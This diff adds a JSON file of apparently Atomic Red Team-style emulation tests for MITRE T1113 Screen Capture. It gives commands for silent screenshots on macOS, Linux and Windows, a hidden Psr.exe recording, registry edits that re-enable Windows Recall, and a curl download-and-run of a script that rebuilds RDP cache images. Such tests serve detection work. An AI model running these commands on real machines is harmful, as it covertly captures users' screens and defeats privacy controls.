@@ -1,0 +1,67 @@
+{
+  "ID": "T1113",
+  "Title": "Screen Capture",
+  "Description": "Adversaries capture screenshots or recordings of a victim's desktop to collect visual information about the system, user activity, or sensitive on-screen content.",
+  "atomic_tests": [
+    {
+      "title": "Screencapture",
+      "auto_generated_guid": "0f47ceb1-720f-4275-96b8-21f0562217ac",
+      "description": "Uses the macOS screencapture command to save a full desktop screenshot to a file.",
+      "command": "screencapture #{output_file}\n"
+    },
+    {
+      "title": "Screencapture (silent)",
+      "auto_generated_guid": "deb7d358-5fbd-4dc4-aecc-ee0054d2d9a4",
+      "description": "Uses the macOS screencapture command with the silent flag to save a full desktop screenshot without sound.",
+      "command": "screencapture -x #{output_file}\n"
+    },
+    {
+      "title": "X Windows Capture",
+      "auto_generated_guid": "8206dd0c-faf6-4d74-ba13-7fbe13dce6ac",
+      "description": "Uses xwd to capture a full X Windows desktop screenshot and opens it for review with xwud.",
+      "command": "xwd -root -out #{output_file}\nxwud -in #{output_file}\n"
+    },
+    {
+      "title": "X Windows Capture (freebsd)",
+      "auto_generated_guid": "562f3bc2-74e8-46c5-95c7-0e01f9ccc65c",
+      "description": "Uses xwd to capture a full X Windows desktop screenshot on FreeBSD and opens it for review with xwud.",
+      "command": "xwd -root -out #{output_file}\nxwud -in #{output_file}\n"
+    },
+    {
+      "title": "Capture Linux Desktop using Import Tool",
+      "auto_generated_guid": "9cd1cccb-91e4-4550-9139-e20a586fcea1",
+      "description": "Uses ImageMagick's import command to capture a full desktop screenshot of the root window.",
+      "command": "import -window root #{output_file}\n"
+    },
+    {
+      "title": "Capture Linux Desktop using Import Tool (freebsd)",
+      "auto_generated_guid": "18397d87-38aa-4443-a098-8a48a8ca5d8d",
+      "description": "Uses ImageMagick's import command on FreeBSD to capture a full desktop screenshot of the root window.",
+      "command": "import -window root #{output_file}\n"
+    },
+    {
+      "title": "Windows Screencapture",
+      "auto_generated_guid": "3c898f62-626c-47d5-aad2-6de873d69153",
+      "description": "Uses the built-in Psr.exe Problem Steps Recorder to capture a sequence of desktop screenshots while simulating a mouse click, then stops recording after a timeout.",
+      "command": "cmd /c start /b psr.exe /start /output #{output_file} /sc 1 /gui 0 /stopevent 12\nAdd-Type -MemberDefinition '[DllImport(\"user32.dll\")] public static extern void mouse_event(int flags, int dx, int dy, int cButtons, int info);' -Name U32 -Namespace W;\n[W.U32]::mouse_event(0x02 -bor 0x04 -bor 0x01, 0, 0, 0, 0);\ncmd /c \"timeout #{recording_time} > NULL && psr.exe /stop\"\n"
+    },
+    {
+      "title": "Windows Screen Capture (CopyFromScreen)",
+      "auto_generated_guid": "e9313014-985a-48ef-80d9-cde604ffc187",
+      "description": "Uses the .NET Graphics.CopyFromScreen API via PowerShell to capture the full virtual screen to a bitmap and save it as an image file.",
+      "command": "Add-Type -AssemblyName System.Windows.Forms\n$screen = [Windows.Forms.SystemInformation]::VirtualScreen\n$bitmap = New-Object Drawing.Bitmap $screen.Width, $screen.Height\n$graphic = [Drawing.Graphics]::FromImage($bitmap)\n$graphic.CopyFromScreen($screen.Left, $screen.Top, 0, 0, $bitmap.Size)\n$bitmap.Save(\"#{output_file}\")\n"
+    },
+    {
+      "title": "Windows Recall Feature Enabled - DisableAIDataAnalysis Value Deleted",
+      "auto_generated_guid": "5a496325-0115-4274-8eb9-755b649ad0fb",
+      "description": "Sets and then deletes the DisableAIDataAnalysis registry value to simulate an adversary re-enabling the Windows Recall screen-capture feature.",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Policies\\Microsoft\\Windows\\WindowsAI\" /v DisableAIDataAnalysis /t REG_DWORD /d 0 /f\nreg delete \"HKEY_CURRENT_USER\\Software\\Policies\\Microsoft\\Windows\\WindowsAI\" /v DisableAIDataAnalysis /f\n"
+    },
+    {
+      "title": "RDP Bitmap Cache Extraction via bmc-tools",
+      "auto_generated_guid": "98f19852-7348-4f99-9e15-6ff4320464c7",
+      "description": "Downloads the ANSSI bmc-tools.py script and runs it against the local RDP bitmap cache directory to reconstruct cached screen images from past RDP sessions.",
+      "command": "$url = 'https://raw.githubusercontent.com/ANSSI-FR/bmc-tools/master/bmc-tools.py'\n$toolsDir = \"$env:TEMP\\bmc-tools.py\"\n \n# create output directory\nNew-Item -ItemType Directory -Path #{output_dir} -Force | Out-Null\n\n# python script download\n& curl.exe -L $url --output $toolsDir\n \n# execution step\nif (Test-Path $toolsDir) { python $toolsDir -s \"#{cache_path}\" -d #{output_dir} -b }\n"
+    }
+  ]
+}
